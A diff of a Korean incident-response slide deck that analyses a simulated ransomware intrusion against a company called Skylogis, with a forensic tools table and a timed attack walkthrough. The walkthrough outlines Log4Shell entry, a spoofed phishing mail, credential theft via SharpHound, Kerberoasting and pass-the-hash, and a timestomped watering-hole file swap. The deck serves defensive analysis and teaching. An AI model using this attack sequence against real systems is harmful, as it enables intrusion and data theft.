-     <ul><li>SKY-PC01 · SKY-DC01 · SKY-FS01 · skylogis-web-ec2 · SKY-DB01 (SKY-API01은 파트너 인증 경유만 확인, 시스템 침해 없음)</li>
-      <li>암호화 파일은 세 호스트 모두 XOR 복원 가능. 웹 다운로드 파일은 .bak으로 복원 가능</li></ul>
+     <ul><li>SKY-PC01 · SKY-DC01 · SKY-FS01 · skylogis-web-ec2 · SKY-DB01</li>
+      <li>웹 다운로드 파일은 .bak으로 복원 가능</li></ul>
     </div>
    </div>
    <div class="grid" style="gap:14px">
     <div class="card alert f"><div class="k">탈취 계정</div><div class="big">5<small>개</small></div><p>svc_backup · Administrator(NTLM 해시, PtH) · EMP-011 · EMP-014 · webapp_user</p></div>
-    <div class="card f"><div class="k">반출 · 두 갈래</div><ul><li>거래처·직원 정보: SKY-DB01 partners·employees를 공격자 셸로 조회 후 18:08경 약 15.7KB 반출 (VPC Flow)</li><li>도메인 정보: SharpHound 결과를 18:21:04 Base64로 클립보드 복사 후 RDP로 반출 (PowerShell 4104)</li></ul></div>
+    <div class="card f"><div class="k">탈취 정보</div><ul><li>거래처·직원 정보: SKY-DB01 partners·employees를 공격자 셸로 조회 후 18:08경 약 15.7KB 반출 (VPC Flow)</li><li>도메인 정보: SharpHound 결과를 18:21:04 Base64로 클립보드 복사 후 RDP로 반출 (PowerShell 4104)</li></ul><p>※ 모두 공격자 서버 10.30.10.20으로 반출</p></div>
     <div class="card f"><div class="k">웹 다운로드 파일</div><p>skylogis_waybill_form.zip 교체본을 18:41:11 사용자 1명이 다운로드 (노출 12/10 18:38 ~ 12/11 10:15)</p></div>
    </div>
   </div>
@@ -807,20 +873,20 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
   <table class="p03-tbl" style="font-size:13px">
    <colgroup><col style="width:70px"><col style="width:330px"><col></colgroup>
    <tr><th>구분</th><th>도구</th><th>용도</th></tr>
-   <tr><td class="g" rowspan="4">수집</td><td class="t">windows-ir-collector</td><td>Windows 휘발성 정보, 이벤트 로그, 레지스트리 등 주요 아티팩트 수집 (메모리 WinPmem, NTFS 메타데이터 RawCopy)</td></tr>
-   <tr><td class="t">linux-ir-collector</td><td>Linux 휘발성 정보, 계정, 지속성, 로그, 무결성 정보 수집 (메모리 AVML, LiME 형식)</td></tr>
-   <tr><td class="t">AWS SSM·CLI·dd</td><td>SSM으로 휘발성 정보 조회, ALB·CloudTrail·VPC Flow·Route 53 로그 다운로드, EBS 스냅샷을 dd·gzip으로 이미지화</td></tr>
-   <tr><td class="t">dd / gzip / Robocopy</td><td>스냅샷 볼륨 이미지화와 압축, VM 폴더 사본 복사</td></tr>
-   <tr><td class="g" rowspan="8">분석</td><td class="t">Eric Zimmerman Tools</td><td>MFTECmd, PECmd, AmcacheParser, RECmd, Registry Explorer, SrumECmd 파싱과 Timeline Explorer 타임라인 검토</td></tr>
-   <tr><td class="t">Hayabusa / Chainsaw / 이벤트 뷰어</td><td>Sigma 룰 기반 이벤트 로그 위협 탐지와 타임라인 생성, 특정 이벤트 ID 검색과 원본 이벤트 확인</td></tr>
-   <tr><td class="t">YARA</td><td>SKYLOCK 랜섬노트 룰로 Windows 수집본 스캔, 웹 서버 메모리 이미지 검토</td></tr>
-   <tr><td class="t">DIE / PEStudio / capa / FLOSS</td><td>악성 파일의 유형, 패킹 여부, 기능, 문자열 확인</td></tr>
-   <tr><td class="t">dnSpy / IDA Pro</td><td>skylock.exe(.NET) 디컴파일, LiOUGKWO.exe(x64) 디스어셈블</td></tr>
-   <tr><td class="t">7-Zip</td><td>악성 압축파일 구조 확인과 페이로드 추출</td></tr>
-   <tr><td class="t">CyberChef / VS Code</td><td>인코딩 문자열 디코딩(Base64), audit·DB 쿼리·메일 서버·방화벽 등 텍스트 로그 확인</td></tr>
-   <tr><td class="t">FTK Imager / tar / grep / Get-FileHash / sha256sum</td><td>디스크 이미지 해시 검증, Linux 수집물 추출, 로그·메모리 문자열 검색, 해시 대조</td></tr>
+   <tr><td class="g" rowspan="4">수집</td><td class="t">windows-ir-collector</td><td>Windows 휘발성 정보·로그·레지스트리 수집</td></tr>
+   <tr><td class="t">linux-ir-collector</td><td>Linux 휘발성 정보·로그·계정 수집</td></tr>
+   <tr><td class="t">AWS SSM·CLI·dd</td><td>AWS 로그 다운로드, EBS 이미지화</td></tr>
+   <tr><td class="t">dd / gzip / Robocopy</td><td>볼륨 이미지화·압축, VM 폴더 복사</td></tr>
+   <tr><td class="g" rowspan="8">분석</td><td class="t">Timeline Explorer / Registry Explorer</td><td>타임라인·레지스트리 검토</td></tr>
+   <tr><td class="t">Hayabusa / 이벤트 뷰어</td><td>이벤트 로그 위협 탐지, 원본 이벤트 확인</td></tr>
+   <tr><td class="t">YARA</td><td>랜섬노트 룰로 수집본 스캔</td></tr>
+   <tr><td class="t">DIE / PEStudio / capa</td><td>파일 유형·패킹·기능·문자열 확인</td></tr>
+   <tr><td class="t">dnSpy / IDA Pro</td><td>skylock.exe 디컴파일, LiOUGKWO.exe 디스어셈블</td></tr>
+   <tr><td class="t">7-Zip</td><td>악성 압축파일 구조 확인</td></tr>
+   <tr><td class="t">CyberChef / VS Code</td><td>Base64 디코딩, 텍스트 로그 확인</td></tr>
+   <tr><td class="t">FTK Imager / tar / PowerShell / sha256sum</td><td>이미지 해시 검증, 수집물 추출, 해시·스크립트 확인</td></tr>
   </table>
-  <p class="p03-src"><b>원칙</b>악성 파일은 실행하지 않고 정적 분석 도구로만 확인했다(1.3).</p>
+  <p class="p03-src"><b>원칙</b>악성 파일은 실행하지 않고 정적 분석 도구로만 확인했다(4장).</p>
  </section>
 
  <!-- 11 영상: 한 장 안에 9편. 단계(→·←, 04에서 돌아오기)는 뼈대의 data-m과 .f 8개(2~9단계 줄)가 맡는다 -->
@@ -894,7 +960,7 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
    <div class="p03-map p03-vd-a"></div>
    <ol>
     <li class="ph">PHASE 1 · 초기 침투</li><li class="st c1"><i>1</i><span>정찰 · Log4Shell</span></li><li class="st c1 f"><i>2</i><span>DB 정보 조회</span></li>
-    <li class="ph">PHASE 2 · 내부 거점</li><li class="st c2 f"><i>3</i><span>사칭 메일 발송</span></li><li class="st c2 f"><i>4</i><span>악성 ZIP 실행</span></li><li class="st c2 f"><i>5</i><span>RDP · 도구 반입</span></li>
+    <li class="ph">PHASE 2 · 내부 거점</li><li class="st c2 f"><i>3</i><span>피싱 메일 발송</span></li><li class="st c2 f"><i>4</i><span>악성 ZIP 실행</span></li><li class="st c2 f"><i>5</i><span>RDP · 도구 반입</span></li>
     <li class="ph">PHASE 3 · 권한 상승</li><li class="st c3 f"><i>6</i><span>AD 권한 상승</span></li>
     <li class="ph">PHASE 4 · 확산 · 암호화</li><li class="st c4 f"><i>7</i><span>워터링 홀 변조</span></li><li class="st c4 f"><i>8</i><span>DC01 암호화 (1개)</span></li><li class="st c4 f"><i>9</i><span>FS01·PC01 암호화 (100개)</span></li>
    </ol>
@@ -926,14 +992,14 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
   {t:152,step:3,title:"가짜 결산 문서 만들기",text:"직원이 의심 없이 열어 볼 만한 결산 문서를 만듭니다."},
   {t:166,step:3,title:"악성 압축파일 만들기",text:"문서를 열면 공격 코드도 함께 실행되도록 압축파일로 포장합니다."},
   {t:189,step:3,kst:"18:10:30",title:"웹 서버로 옮기기",text:"장악한 웹 서버에 메일 발송 도구와 악성 압축파일을 내려받습니다."},
-  {t:205,step:3,kst:"18:10:58",title:"사칭 메일 발송",text:"내부 메일 서버를 거쳐, 직원이 보낸 것처럼 꾸민 메일을 보냅니다."},
+  {t:205,step:3,kst:"18:10:58",title:"피싱 메일 발송",text:"내부 메일 서버를 거쳐, 직원이 보낸 것처럼 꾸민 메일을 보냅니다."},
   {t:226,step:4,kst:"18:11:33",title:"직원이 메일을 확인",text:"직원 PC에 12월 결산 제출을 요청하는 메일이 도착했습니다."},
   {t:252,step:4,kst:"18:11:54",title:"첨부파일 실행",text:"압축파일 속 문서를 열자, 뒤에서 공격 코드가 함께 실행됩니다."},
   {t:258,step:4,kst:"18:11:56",title:"직원 PC 연결",text:"직원 PC가 공격자에게 연결되어 명령을 받기 시작합니다."},
   {t:270,step:4,kst:"18:12:32",title:"PC 정보 확인",text:"로그인한 계정의 권한과 PC의 네트워크 정보를 확인합니다."},
   {t:289,step:4,kst:"18:13:26",title:"관리자 계정 찾기",text:"회사 계정을 관리하는 서버와 도메인 관리자 계정 목록을 조회합니다."},
   {t:329,step:5,kst:"18:15:57",title:"원격 데스크톱 접속",text:"탈취한 직원 계정으로 직원 PC 화면에 직접 들어갑니다."},
-  {t:367,step:5,kst:"18:18:58",title:"공격 도구 내려받기",text:"직원 PC에서 공격자 서버에 접속해 공격 도구를 내려받습니다."},
+  {t:367,step:5,kst:"18:18:54",title:"공격 도구 내려받기",text:"직원 PC에서 공격자 서버에 접속해 공격 도구를 내려받습니다."},
   {t:379,step:6,kst:"18:19:12",title:"도메인 정보 수집",text:"SharpHound로 회사 전체의 계정과 PC, 권한 관계를 모읍니다."},
   {t:418,step:6,kst:"18:21:04",title:"수집 결과 빼내기",text:"결과 파일을 글자로 바꿔 복사한 뒤 공격자 PC로 가져갑니다."},
   {t:506,step:6,title:"노릴 계정 정하기",text:"권한 관계도에서 다음에 노릴 서비스 계정을 찾습니다."},
@@ -943,7 +1009,7 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
   {t:697,step:6,kst:"18:35:19",title:"도메인 컨트롤러 장악",text:"비밀번호 없이 해시만으로 관리자가 되어 SKY-DC01에 들어갑니다."},
   {t:749,step:7,kst:"18:37:42",title:"웹 서버 재침투",text:"같은 Log4Shell 공격으로 웹 서버에 다시 들어갑니다."},
   {t:757,step:7,title:"악성 양식 파일 내려받기",text:"거래처용 양식과 이름이 같은 악성 파일을 웹 서버에 내려받습니다."},
-  {t:767,step:7,kst:"18:38:25",title:"파일 바꿔치기",text:"정상 양식 파일을 악성 파일로 바꾸고, 수정 시각까지 원래대로 맞춥니다."},
+  {t:767,step:7,kst:"18:38:25",title:"파일 교체",text:"정상 양식 파일을 악성 파일로 바꾸고, 수정 시각까지 원래대로 맞춥니다."},
   {t:794,step:8,kst:"18:42:42",title:"재무 파일 암호화",text:"SKY-DC01의 재무 파일을 암호화하고 원본을 지웁니다."},
   {t:806,step:8,kst:"18:42:53",title:"랜섬노트 남기기",text:"돈을 요구하는 안내문을 같은 폴더에 남깁니다."},
   {t:823,step:8,title:"암호화 결과 확인",text:"파일 이름 끝에 .SKYLOCK이 붙은 것을 확인합니다."},
@@ -1001,8 +1067,8 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
   {kind:'zoom',t0:230.35,t1:231.3,at:BODY}, // 첫 메일 본문
   {kind:'drag',t0:231.3,sel:232.95,t1:233.27,at:BODY}, // 저녁 회식 약속
   {kind:'zoom',t0:233.27,t1:234,at:BODY},
-  {kind:'zoom',t0:234,t1:236.15,at:LIST}, // 사칭 메일 고르기
-  {kind:'zoom',t0:236.15,t1:238.6,at:BODY}, // 사칭 메일 본문
+  {kind:'zoom',t0:234,t1:236.15,at:LIST}, // 피싱 메일 고르기
+  {kind:'zoom',t0:236.15,t1:238.6,at:BODY}, // 피싱 메일 본문
   {kind:'drag',t0:238.6,sel:239.2,t1:239.57,at:BODY}, // 보낸 사람 이름
   {kind:'zoom',t0:239.57,t1:240.6,at:BODY},
   {kind:'drag',t0:240.6,sel:241.33,t1:241.7,at:BODY}, // 12월 결산 관련 서류
@@ -1077,7 +1143,7 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
   {t0:761.2,t1:761.437,row:49,col:27,n:91,up:1,ran:true}, // curl 악성 양식 파일
   {kind:'zoom',t0:761.5,t1:764.2,at:AT(300,49)}, // 악성 파일 sha256sum
   {t0:768,t1:768.35,row:49,col:27,n:114}, // cp 원본 .bak
-  {t0:771.75,t1:772.15,row:49,col:27,n:87}, // cp 바꿔치기
+  {t0:771.75,t1:772.15,row:49,col:27,n:87}, // cp 교체
   {t0:776.75,t1:777.15,row:49,col:27,n:120}, // touch -r
   {t0:780.3,t1:780.7,row:49,col:27,n:58,still:true}, // stat
   {kind:'zoom',t0:794,t1:803.1,at:DC}, // 8편 파일 암호화
@@ -1393,7 +1459,7 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
 // 파트 파일을 따로 열면 다른 파트의 요소가 없다. 슬라이드 전용 초기화는 요소가 있을 때만 한다.
 const S=[...document.querySelectorAll('.slide')],stage=document.getElementById('stage');
 // TOC는 build.py가 각 파트의 data-title로 채운다: [파일, 파트 이름, [제목…]]. TC는 지금 파트 번호(주소에 .html이 없어도 된다), 합친 파일이면 -1
-const TOC=[["00-opening.html", "시작", ["표지", "목차"]], ["01-company-infra.html", "회사·인프라", ["간지 · 회사", "회사 소개", "팀 소개", "프로젝트 진행", "4주 일정", "인프라 소개", "실제 환경"]], ["02-incident.html", "침해사고 개요", ["간지 · 사고", "피해 한 줄", "침해사고 개요", "분석 대상 7대", "초동대응과 증거 보존", "인터뷰"]], ["03-analysis.html", "분석", ["간지 · 분석", "분석 · 공격 흐름", "분석 · 웹 서버 침투", "분석 · DB 조회", "분석 · 사칭 메일", "분석 · PC 감염 ① 압축파일 실행", "분석 · PC 감염 ② 리버스 셸과 정찰", "분석 · RDP 장악과 도구 반입", "분석 · 계정 탈취", "분석 · 권한 상승", "분석 · 워터링 홀", "분석 · 파일 암호화", "분석 · 타임라인", "분석 · 악성코드", "분석 · 악성코드 ② LiOUGKWO.exe", "분석 · IOC", "분석 · 영향", "분석 · 분석 도구", "공격 영상"]], ["04-response.html", "원인·대응", ["간지 · 대응", "기술적 원인", "관리적 원인", "조치", "재발방지 검증"]], ["05-ai.html", "AI 관제", ["AI 관제 · 표지", "왜 만들었나", "버린 설계 셋 · 네 원칙", "8단계 파이프라인", "로그 수집", "원본 로그 정규화", "AI 판단 프롬프트", "실시간 관제 화면", "분석가에게 넘기기", "이 도구의 자리"]], ["06-closing.html", "마무리", ["마무리"]]],TC=TOC.findIndex(p=>location.pathname.replace(/\.html$/,'').endsWith('/'+p[0].replace(/\.html$/,'')));
+const TOC=[["00-opening.html", "시작", ["표지", "팀 소개", "프로젝트 진행", "4주 일정", "목차"]], ["01-company-infra.html", "회사·인프라", ["간지 · 회사", "회사 소개", "인프라 소개", "실제 환경"]], ["02-incident.html", "침해사고 개요", ["간지 · 사고", "피해 한 줄", "침해사고 개요", "분석 대상 7대", "초동대응과 증거 보존", "인터뷰"]], ["03-analysis.html", "분석", ["간지 · 분석", "분석 · 공격 흐름", "분석 · 웹 서버 침투", "분석 · DB 조회", "분석 · 피싱 메일", "분석 · PC 감염 ① 압축파일 실행", "분석 · PC 감염 ② 리버스 셸과 정찰", "분석 · RDP 장악과 도구 반입", "분석 · 계정 탈취 ① 도메인 정보 수집·반출", "분석 · 계정 탈취 ② Kerberoasting", "분석 · 계정 탈취 ③ 계정 전환과 Mimikatz", "분석 · 권한 상승", "분석 · 워터링 홀", "분석 · 파일 암호화", "분석 · 타임라인", "분석 · 악성코드", "분석 · 악성코드 ② LiOUGKWO.exe", "분석 · IOC", "분석 · 영향", "분석 · 분석 도구", "공격 영상"]], ["04-response.html", "원인·대응", ["간지 · 대응", "기술적 원인 · 웹 서버 침투", "기술적 원인 · 업무 PC 감염", "기술적 원인 · 권한 획득", "기술적 원인 · 확산·암호화", "관리적 원인", "조치", "재발방지 검증", "대응 지침", "유형별 대응 매뉴얼"]], ["05-ai.html", "AI 관제", ["AI 관제 · 표지", "왜 만들었나", "버린 설계 셋 · 네 원칙", "8단계 파이프라인", "로그 수집", "원본 로그 정규화", "AI 판단 프롬프트", "실시간 관제 화면", "사건 집중 분석", "관제탑은 AI, 조종은 사람"]], ["06-closing.html", "마무리", ["마무리"]]],TC=TOC.findIndex(p=>location.pathname.replace(/\.html$/,'').endsWith('/'+p[0].replace(/\.html$/,'')));
 // 발표 전체의 제목 목록. 목차 카드의 GATE 번호와 장수는 이것으로 센다
 const ALL=TC>=0?TOC.flatMap(p=>p[2]):S.map(s=>s.dataset.title);
 // 제목으로 이동. 이 파일에 없으면 그 장이 있는 파트 파일을 연다
@@ -1405,7 +1471,7 @@ function frags(s){return [...s.querySelectorAll('.f')]}
 const RP=document.getElementById('rpath'),RD=document.getElementById('rdone'),RL=RP?RP.getTotalLength():0,RPL=document.getElementById('rplane'),RSV=document.getElementById('rsvg');
 const RW=[...document.querySelectorAll('.leg2')].map((c,k)=>{const cx=(k+.5)/document.querySelectorAll('.leg2').length*1112;let best=0,bd=1e9;for(let L=0;L<=RL;L+=2){const d=Math.abs(RP.getPointAtLength(L).x-cx);if(d<bd){bd=d;best=L}}return best});
 if(RP)document.getElementById('rwps').innerHTML=RW.map((L,k)=>{const p=RP.getPointAtLength(L);return `<div class="rwp ${k===1?'r':''}" style="left:${p.x/1112*100}%;top:${p.y}px">${String(k*2+1).padStart(2,'0')}</div>`}).join('');
-document.querySelectorAll('.leg2').forEach((c,k)=>{const t=ALL.indexOf(c.dataset.go);const ds=[...document.querySelectorAll('.leg2')].map(x=>ALL.indexOf(x.dataset.go)),e2=(k<ds.length-1?ds[k+1]:ALL.length)-1+1,P=v=>String(v).padStart(2,'0');c.querySelector('.lf span').textContent=`GATE ${P(t+1)} – ${P(e2)} · ${e2-t}장`;c.querySelector('.gt').textContent='바로 가기 →';
+document.querySelectorAll('.leg2').forEach((c,k)=>{const t=ALL.indexOf(c.dataset.go);const ds=[...document.querySelectorAll('.leg2')].map(x=>ALL.indexOf(x.dataset.go)),e2=(k<ds.length-1?ds[k+1]:ALL.indexOf('마무리')),P=v=>String(v).padStart(2,'0');c.querySelector('.lf span').textContent=`GATE ${P(t+1)} – ${P(e2)} · ${e2-t}장`;c.querySelector('.gt').textContent='→';
  c.addEventListener('click',e=>{e.stopPropagation();goTitle(c.dataset.go)})});
 if(RD)RD.style.strokeDasharray=RL;let RCUR=0,RA=0;
 function rpos(L){const w=RSV.getBoundingClientRect().width/1112||1,p=RP.getPointAtLength(L),q=RP.getPointAtLength(Math.min(RL,L+3)),a=Math.atan2(q.y-p.y,q.x-p.x)*180/Math.PI;
@@ -1433,7 +1499,7 @@ function show(){
  if(s.dataset.title==='인프라 소개')infMode(step>3?0:step);
  if(s.dataset.title==='로그 수집'&&typeof cmRender==='function'){const v=step>=1?'r4':'n12';if(CMV!==v){CMV=v;cmRender()}}
  if(s.dataset.title==='원본 로그 정규화'&&typeof jstep==='function')jstep(Math.min(step,3));
- if(s.dataset.title==='목차')rfly(Math.min(step,4)-1);
+ if(s.dataset.title==='목차')rfly(Math.min(step,RW.length)-1);
  history.replaceState(null,'','#'+(i+1));
 }
 function go(d){
